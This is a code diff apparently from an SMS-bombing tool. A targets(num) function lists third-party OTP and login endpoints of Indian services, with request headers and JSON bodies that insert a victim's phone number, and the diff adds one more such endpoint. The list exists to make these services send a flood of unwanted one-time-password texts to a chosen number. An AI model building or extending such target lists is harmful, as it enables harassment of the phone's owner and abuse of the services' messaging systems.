@@ -18,6 +18,7 @@ function targets(num) {
   const a = (name, type, url, method, headers, body) => ({ name, type, url, method, headers, body });
 
   return [
+    a("App","SMS","https://app.redcliffelabs.com/api/v1/notification/send_otp/?from=website&is_resend=true","POST",{"accept":"*/*","accept-language":"en-US,en;q=0.9","content-type":"application/json"},J({"phone_number":n,"short":true,"country_code":"+91","medium":""})),
     a("Chcommunication","SMS","https://chcommunication.api.hungama.com/v1/communication/otp","POST",{"accept":"application/json, text/plain, */*","accept-language":"en-US,en;q=0.9","content-type":"application/json","origin":"https://www.hungama.com","referer":"https://www.hungama.com/","user-agent":"Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/137.0.0.0 Mobile Safari/537.36"},J({"mobileNo":n,"countryCode":"+91","appCode":"un","messageId":"1","emailId":"","subject":"Register","priority":"1","device":"web","variant":"v1","templateCode":1})),
     a("Api","SMS","https://api.getvisitapp.com/v3/new-auth/login-phone","POST",{"accept":"*/*","accept-language":"en-US,en;q=0.9","content-type":"application/json"},J({"phone":n,"countryCode":91,"platform":"WEB","ssoInfo":null,"storedUTMParams":{"utmSource":"","utmCampaign":"Web LP - labs"},"emailCode":"","evId":""})),
     a("Prod-api","SMS","https://prod-api.refyne.co.in/auth/v3/send-otp","POST",{"accept":"application/json, text/plain, */*","accept-language":"en-US,en;q=0.9","content-type":"application/json"},J({"channel":"SMS","recipient":n})),
